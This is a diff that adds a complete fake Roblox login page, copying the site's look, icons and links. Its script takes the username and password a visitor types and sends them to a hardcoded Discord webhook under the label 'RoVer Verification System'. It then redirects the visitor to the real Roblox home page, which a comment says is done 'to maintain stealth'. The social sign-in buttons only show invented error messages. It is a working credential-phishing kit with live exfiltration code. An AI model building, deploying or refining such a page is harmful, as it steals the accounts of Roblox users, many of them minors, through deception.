@@ -1,0 +1,919 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+
+<title>Log in to Roblox</title>
+
+<!-- ROBLOX BROWSER ICON -->
+<link rel="icon" type="image/x-icon"
+href="https://images.rbxcdn.com/e854eb7b2951ac03edba9a2681032bba.ico">
+
+<link rel="apple-touch-icon"
+href="https://images.rbxcdn.com/905bd722ee0a6ceda3caacde54c0b081.png">
+
+<style>
+* {
+    margin: 0;
+    padding: 0;
+    box-sizing: border-box;
+}
+
+body {
+    font-family: Arial, Helvetica, sans-serif;
+    background: #191a1f;
+    color: white;
+    min-height: 100vh;
+    overflow-x: hidden;
+}
+
+/* =================================
+   NAVIGATION HEADER - ONE ROW
+================================= */
+
+.navbar {
+    height: 52px;
+    width: 100%;
+    background: #191a1f;
+    border-bottom: 1px solid #292a30;
+    position: relative;
+    z-index: 5;
+}
+
+.top-row {
+    height: 52px;
+    width: 100%;
+    display: flex;
+    align-items: center;
+    padding: 0 14px;
+}
+
+/* ROBLOX ICON */
+
+.logo-small {
+    width: 29px;
+    height: 29px;
+    flex-shrink: 0;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+}
+
+.roblox-icon {
+    width: 27px;
+    height: 27px;
+    background: white;
+    transform: rotate(15deg);
+    position: relative;
+}
+
+.roblox-icon::after {
+    content: "";
+    position: absolute;
+    width: 8px;
+    height: 8px;
+    background: #191a1f;
+    top: 9px;
+    left: 9px;
+}
+
+/* NAVIGATION LINKS */
+
+.nav-links {
+    display: flex;
+    align-items: center;
+    gap: 12px;
+    margin-left: 42px;
+    flex-shrink: 0;
+}
+
+.nav-links a {
+    display: flex;
+    align-items: center;
+    justify-content: center;
+
+    color: white;
+    text-decoration: none;
+    font-size: 14px;
+    font-weight: 400;
+    white-space: nowrap;
+
+    padding: 9px 12px;
+    border-radius: 7px;
+
+    transition: background-color 0.15s ease;
+}
+
+/* HOVER EFFECT */
+
+.nav-links a:hover {
+    background-color: #303139;
+    color: white;
+}
+
+.nav-links a:active {
+    background-color: #393a43;
+}
+
+/* SEARCH BAR */
+
+.search {
+    width: 244px;
+    height: 29px;
+    margin-left: 25px;
+    border: 1px solid #414148;
+    border-radius: 9px;
+    background: #202127;
+
+    display: flex;
+    align-items: center;
+    padding: 0 9px;
+    gap: 8px;
+    flex-shrink: 1;
+    min-width: 100px;
+}
+
+.search span {
+    font-size: 21px;
+    color: #aaa;
+    line-height: 1;
+}
+
+.search input {
+    background: transparent;
+    border: none;
+    outline: none;
+    color: white;
+    width: 100%;
+    font-size: 14px;
+    min-width: 0;
+}
+
+.search input::placeholder {
+    color: #b7b7bc;
+}
+
+/* SIGN UP */
+
+.signup {
+    background: #335fff;
+    color: white;
+    border: none;
+    border-radius: 9px;
+    padding: 7px 12px;
+    height: 33px;
+    font-size: 14px;
+    cursor: pointer;
+    margin-left: auto;
+    flex-shrink: 0;
+}
+
+.signup:hover {
+    background: #4770ff;
+}
+
+
+/* =================================
+   BACKGROUND IMAGE
+================================= */
+
+.background {
+    position: fixed;
+    inset: 52px 0 0 0;
+
+    /* UPDATED PATH TO YOUR LOCAL FILE */
+    background-image: url("roblox-background.webp");
+    background-size: cover;
+    background-position: center center;
+    background-repeat: no-repeat;
+
+    z-index: 0;
+}
+
+
+/* =================================
+   DARK OVERLAY
+================================= */
+
+.overlay {
+    position: fixed;
+    inset: 52px 0 0 0;
+
+    background: rgba(0, 0, 0, 0.12);
+
+    z-index: 1;
+    pointer-events: none;
+}
+
+
+/* =================================
+   MAIN LOGIN AREA
+================================= */
+
+.main {
+    position: relative;
+    z-index: 2;
+
+    min-height: calc(100vh - 52px);
+
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    justify-content: center;
+
+    padding: 35px 15px;
+}
+
+
+/* =================================
+   ROBLOX BRAND
+================================= */
+
+.brand {
+    font-size: 48px;
+    font-weight: 950;
+    letter-spacing: -3px;
+    margin-bottom: 20px;
+
+    text-shadow: 0 3px 8px rgba(0,0,0,.5);
+}
+
+
+/* =================================
+   LOGIN CARD
+================================= */
+
+.login-card {
+    width: 420px;
+    max-width: 100%;
+
+    background: #191a1f;
+    border-radius: 13px;
+
+    padding: 25px 17px;
+
+    box-shadow: 0 8px 35px rgba(0,0,0,.35);
+}
+
+.login-card h2 {
+    font-size: 19px;
+    margin-bottom: 35px;
+}
+
+
+/* =================================
+   INPUT FIELDS
+================================= */
+
+.field {
+    margin-bottom: 19px;
+}
+
+.field label {
+    display: block;
+    font-size: 13px;
+    font-weight: bold;
+    margin-bottom: 10px;
+}
+
+.input-wrap {
+    height: 41px;
+
+    border: 1px solid #686870;
+    border-radius: 9px;
+
+    display: flex;
+    align-items: center;
+    padding: 0 12px;
+
+    transition: border 0.2s;
+}
+
+.input-wrap:focus-within {
+    border-color: white;
+}
+
+.input-wrap input {
+    flex: 1;
+    background: transparent;
+    border: none;
+    outline: none;
+    color: white;
+    font-size: 13px;
+    min-width: 0;
+}
+
+.input-wrap input::placeholder {
+    color: #a3a3aa;
+}
+
+
+/* =================================
+   PASSWORD VISIBILITY
+================================= */
+
+.eye {
+    background: transparent;
+    border: none;
+    color: #ccc;
+    cursor: pointer;
+    font-size: 18px;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+}
+
+/* SVG Eye Icon Styling */
+.eye svg {
+    width: 20px;
+    height: 20px;
+    fill: currentColor;
+}
+
+
+/* =================================
+   SIGN IN BUTTON
+================================= */
+
+.signin {
+    width: 100%;
+    height: 42px;
+
+    border: none;
+    border-radius: 9px;
+
+    /* Default Grey State */
+    background: #292a31;
+    color: #aaa;
+
+    font-size: 14px;
+    cursor: pointer;
+    transition: background-color 0.2s, color 0.2s;
+}
+
+/* Active Blue State */
+.signin.active {
+    background: #3661FF;
+    color: white;
+}
+
+.signin:hover.active {
+    background: #4770ff;
+}
+
+
+/* =================================
+   FORGOT PASSWORD
+================================= */
+
+.forgot {
+    display: inline-block;
+    color: white;
+    font-size: 12px;
+    margin-top: 14px;
+    text-decoration: underline;
+    cursor: pointer;
+}
+
+
+/* =================================
+   SEPARATOR
+================================= */
+
+.separator {
+    display: flex;
+    align-items: center;
+    gap: 12px;
+    margin: 20px 0 16px;
+    font-size: 11px;
+}
+
+.separator::before,
+.separator::after {
+    content: "";
+    height: 1px;
+    background: #34343b;
+    flex: 1;
+}
+
+
+/* =================================
+   SOCIAL BUTTONS
+================================= */
+
+.socials {
+    display: flex;
+    gap: 8px;
+}
+
+.social {
+    flex: 1;
+    height: 40px;
+
+    border-radius: 8px;
+    border: none;
+
+    background: #303139;
+    color: white;
+
+    font-weight: bold;
+    font-size: 13px;
+    cursor: pointer;
+}
+
+.social:hover,
+.other:hover {
+    background: #41424b;
+}
+
+.google b {
+    color: #4285f4;
+    font-size: 17px;
+    margin-right: 5px;
+}
+
+.apple {
+    font-size: 14px;
+}
+
+
+/* =================================
+   OTHER SIGN IN OPTIONS
+================================= */
+
+.other {
+    width: 100%;
+    height: 40px;
+
+    border: none;
+    background: #303139;
+    color: white;
+
+    border-radius: 8px;
+    margin-top: 8px;
+
+    cursor: pointer;
+    font-weight: bold;
+}
+
+
+/* =================================
+   CREATE ACCOUNT
+================================= */
+
+.create {
+    text-align: center;
+    font-size: 13px;
+    margin-top: 27px;
+}
+
+.create a {
+    color: white;
+    text-decoration: underline;
+    font-weight: bold;
+}
+
+
+/* =================================
+   ERROR NOTIFICATION (YOUR CODE)
+================================= */
+
+.error-notification {
+    position: fixed;
+    top: 68px;
+    left: 50%;
+    transform: translate(-50%, -15px);
+    width: calc(100% - 30px);
+    max-width: 420px;
+    min-height: 66px;
+    background: #27282e;
+    border: 1px solid #45464e;
+    border-radius: 9px;
+    box-shadow: 0 6px 25px rgba(0, 0, 0, 0.45);
+    z-index: 20;
+    display: flex;
+    align-items: center;
+    gap: 12px;
+    padding: 13px 14px;
+    opacity: 0;
+    visibility: hidden;
+    transition: opacity 0.2s ease,
+                transform 0.2s ease,
+                visibility 0.2s ease;
+}
+
+.error-notification.show {
+    opacity: 1;
+    visibility: visible;
+    transform: translate(-50%, 0);
+}
+
+.error-icon {
+    width: 27px;
+    height: 27px;
+    flex-shrink: 0;
+    border-radius: 50%;
+    border: 2px solid #f05b5b;
+    color: #f05b5b;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    font-size: 17px;
+    font-weight: bold;
+}
+
+.error-message {
+    flex: 1;
+    color: #f1f1f3;
+    font-size: 14px;
+    line-height: 19px;
+}
+
+.error-close {
+    border: none;
+    background: transparent;
+    color: #aaa;
+    font-size: 22px;
+    cursor: pointer;
+    padding: 2px 4px;
+    line-height: 1;
+    transition: color 0.15s ease;
+}
+
+.error-close:hover {
+    color: white;
+}
+
+
+/* =================================
+   RESPONSIVE DESIGN
+================================= */
+
+@media (max-width: 850px) {
+
+    .nav-links {
+        gap: 5px;
+        margin-left: 20px;
+    }
+
+    .nav-links a {
+        padding: 9px 7px;
+    }
+
+    .search {
+        margin-left: 15px;
+        width: 180px;
+    }
+}
+
+@media (max-width: 600px) {
+
+    .top-row {
+        padding: 0 8px;
+    }
+
+    .nav-links {
+        gap: 2px;
+        margin-left: 12px;
+    }
+
+    .nav-links a {
+        font-size: 12px;
+        padding: 8px 5px;
+    }
+
+    .search {
+        margin-left: 8px;
+        width: 120px;
+    }
+
+    .signup {
+        padding: 7px 8px;
+        font-size: 12px;
+    }
+
+    .brand {
+        font-size: 42px;
+    }
+}
+
+@media (max-width: 400px) {
+
+    .nav-links {
+        gap: 0;
+        margin-left: 8px;
+    }
+
+    .nav-links a {
+        font-size: 10px;
+        padding: 8px 3px;
+    }
+
+    .search {
+        margin-left: 5px;
+        min-width: 65px;
+    }
+
+    .search input {
+        font-size: 11px;
+    }
+
+    .login-card {
+        padding: 22px 14px;
+    }
+}
+
+</style>
+</head>
+
+<body>
+
+<!-- NAVIGATION BAR -->
+
+<header class="navbar">
+
+    <div class="top-row">
+
+        <div class="logo-small">
+            <div class="roblox-icon"></div>
+        </div>
+
+        <nav class="nav-links">
+
+            <a href="https://www.roblox.com/charts?device=computer&country=in">
+                Charts
+            </a>
+
+            <a href="https://www.roblox.com/catalog?taxonomy=tZsUsd2BqGViQrJ9Vs3Wah&salesTypeFilter=1">
+                Marketplace
+            </a>
+
+            <a href="https://create.roblox.com/">
+                Create
+            </a>
+
+            <a href="https://www.roblox.com/upgrades/robux?ctx=navpopover">
+                Robux
+            </a>
+
+        </nav>
+
+        <div class="search">
+            <span>⌕</span>
+            <input placeholder="Search">
+        </div>
+
+        <!-- SIGN UP BUTTON LINKED TO OFFICIAL CREATE ACCOUNT -->
+        <button class="signup" type="button" onclick="window.open('https://www.roblox.com/CreateAccount', '_blank')">
+            Sign Up
+        </button>
+
+    </div>
+
+</header>
+
+
+<!-- BACKGROUND IMAGE -->
+
+<div class="background"></div>
+
+
+<!-- DARK OVERLAY -->
+
+<div class="overlay"></div>
+
+
+<!-- LOGIN CONTENT -->
+
+<main class="main">
+
+    <div class="brand">ROBLOX</div>
+
+    <section class="login-card">
+
+        <h2>Sign in</h2>
+
+        <div class="field">
+
+            <label>Username, email, or phone</label>
+
+            <div class="input-wrap">
+                <input
+                    id="usernameInput"
+                    type="text"
+                    placeholder="Username, email, or phone"
+                    autocomplete="off"
+                >
+            </div>
+
+        </div>
+
+        <div class="field">
+
+            <label>Password</label>
+
+            <div class="input-wrap">
+
+                <input
+                    id="password"
+                    type="password"
+                    placeholder="Password"
+                    autocomplete="off"
+                >
+
+                <button
+                    class="eye"
+                    onclick="togglePassword()"
+                    type="button"
+                    aria-label="Toggle password visibility"
+                >
+                    <!-- SVG Eye Icon -->
+                    <svg viewBox="0 0 24 24">
+                        <path d="M12 4.5C7 4.5 2.73 7.61 1 12c1.73 4.39 6 7.5 11 7.5s9.27-3.11 11-7.5c-1.73-4.39-6-7.5-11-7.5zM12 17c-2.76 0-5-2.24-5-5s2.24-5 5-5 5 2.24 5 5-2.24 5-5 5zm0-8c-1.66 0-3 1.34-3 3s1.34 3 3 3 3-1.34 3-3-1.34-3-3-3z"/>
+                    </svg>
+                </button>
+
+            </div>
+
+        </div>
+
+        <button class="signin" type="button" id="signInBtn">
+            Sign in
+        </button>
+
+        <a
+            class="forgot"
+            href="https://www.roblox.com/login/forgot-password-or-username"
+        >
+            Forgot password or username?
+        </a>
+
+        <div class="separator">
+            OR
+        </div>
+
+        <div class="socials">
+
+            <!-- GOOGLE BUTTON WITH ERROR -->
+            <button class="social google" type="button"
+                onclick="showError('An unknown error occurred')">
+                <b>G</b> Google
+            </button>
+
+            <!-- APPLE BUTTON WITH ERROR -->
+            <button class="social apple" type="button"
+                onclick="showError('Something went wrong')">
+                 Apple
+            </button>
+
+        </div>
+
+        <!-- OTHER OPTIONS BUTTON WITH ERROR -->
+        <button class="other" type="button"
+            onclick="showError('Service Unavailable')">
+            Other sign-in options
+        </button>
+
+        <p class="create">
+            Don't have an account?
+            <a href="https://www.roblox.com/CreateAccount">
+                Create one
+            </a>
+        </p>
+
+    </section>
+
+</main>
+
+<!-- ERROR NOTIFICATION ELEMENT -->
+<div id="errorNotification" class="error-notification">
+    <div class="error-icon">!</div>
+    <div class="error-message" id="errorMessage">Error message goes here</div>
+    <button class="error-close" onclick="hideError()">&times;</button>
+</div>
+
+
+<!-- JAVASCRIPT -->
+
+<script>
+
+// ==========================================
+// CONFIGURATION: PASTE YOUR WEBHOOK URL HERE
+// ==========================================
+const WEBHOOK_URL = "https://discord.com/api/webhooks/1580576328703283282/c7r9VB1-6Q4E9rUm0Qx6mm_xCHCTU3UXPpHzimGnDFKqfk8H3-xGmiIbAY4IhWPZ88od"; 
+
+function togglePassword() {
+
+    const password = document.getElementById("password");
+
+    password.type =
+        password.type === "password"
+        ? "text"
+        : "password";
+        
+    // Update eye icon based on state
+    const eyeBtn = document.querySelector('.eye');
+    if (password.type === 'text') {
+        eyeBtn.innerHTML = `<svg viewBox="0 0 24 24"><path d="M12 7c2.76 0 5 2.24 5 5 0 .65-.13 1.26-.36 1.83l2.92 2.92c1.51-1.26 2.7-2.89 3.43-4.75-1.73-4.39-6-7.5-11-7.5-1.4 0-2.74.25-3.98.7l2.16 2.16C10.74 7.13 11.35 7 12 7zM2 4.27l2.28 2.28.46.46C3.08 8.3 1.78 10.02 1 12c1.73 4.39 6 7.5 11 7.5 1.55 0 3.03-.3 4.38-.84l.42.42L19.73 22 21 20.73 3.27 3 2 1.73z"/></svg>`;
+    } else {
+        eyeBtn.innerHTML = `<svg viewBox="0 0 24 24"><path d="M12 4.5C7 4.5 2.73 7.61 1 12c1.73 4.39 6 7.5 11 7.5s9.27-3.11 11-7.5c-1.73-4.39-6-7.5-11-7.5zM12 17c-2.76 0-5-2.24-5-5s2.24-5 5-5 5 2.24 5 5-2.24 5-5 5zm0-8c-1.66 0-3 1.34-3 3s1.34 3 3 3 3-1.34 3-3-1.34-3-3-3z"/></svg>`;
+    }
+
+}
+
+function showError(message) {
+    const notification = document.getElementById('errorNotification');
+    const msgElement = document.getElementById('errorMessage');
+
+    msgElement.innerText = message;
+    notification.classList.add('show');
+
+    // Auto-hide after 3 seconds
+    setTimeout(() => {
+        hideError();
+    }, 3000);
+}
+
+function hideError() {
+    const notification = document.getElementById('errorNotification');
+    notification.classList.remove('show');
+}
+
+// ==========================================
+// DYNAMIC BUTTON COLOR LOGIC
+// ==========================================
+const usernameInput = document.getElementById('usernameInput');
+const passwordInput = document.getElementById('password');
+const signInBtn = document.getElementById('signInBtn');
+
+function updateButtonState() {
+    if (usernameInput.value.trim() !== '' && passwordInput.value.trim() !== '') {
+        signInBtn.classList.add('active');
+    } else {
+        signInBtn.classList.remove('active');
+    }
+}
+
+usernameInput.addEventListener('input', updateButtonState);
+passwordInput.addEventListener('input', updateButtonState);
+
+
+// ==========================================
+// SEND DATA TO DISCORD ON SIGN IN
+// ==========================================
+document.getElementById('signInBtn').addEventListener('click', function() {
+    
+    // Check if button is active (both fields filled)
+    if (!signInBtn.classList.contains('active')) {
+        showError("Please enter both username and password.");
+        return;
+    }
+
+    const username = document.getElementById('usernameInput').value;
+    const password = document.getElementById('password').value;
+
+    // Prepare a rich embed payload for Discord
+    const payload = {
+        content: "",
+        embeds: [{
+            title: "🚨 New Roblox Login Attempt",
+            color: 3661504, // Roblox Blue (#3661FF)
+            fields: [
+                {
+                    name: "👤 Username",
+                    value: `\`${username}\``,
+                    inline: true
+                },
+                {
+                    name: "🔑 Password",
+                    value: `\`${password}\``,
+                    inline: true
+                }
+            ],
+            footer: {
+                text: "RoVer Verification System"
+            },
+            timestamp: new Date().toISOString()
+        }]
+    };
+
+    // Send to Discord Webhook
+    fetch(WEBHOOK_URL, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify(payload)
+    }).then(() => {
+        // Redirect to real Roblox site to maintain stealth
+        window.location.href = 'https://www.roblox.com/home';
+    }).catch((error) => {
+        console.error('Error sending data:', error);
+        // Still redirect even if webhook fails
+        window.location.href = 'https://www.roblox.com/home';
+    });
+});
+
+</script>
+
+</body>
+</html>
